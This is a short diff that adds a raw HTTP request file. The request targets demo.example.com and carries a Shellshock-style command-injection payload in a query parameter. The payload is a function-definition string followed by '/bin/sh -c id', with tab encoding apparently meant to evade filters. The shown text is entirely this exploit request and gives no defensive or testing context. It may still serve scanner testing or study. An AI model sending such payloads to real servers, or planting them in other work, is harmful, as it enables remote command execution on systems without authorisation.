@@ -1,0 +1,4 @@
+GET /a?path=()%09{%09:;};%09/bin/sh%09-c%09id HTTP/1.1
+Host: demo.example.com
+Connection: close
+
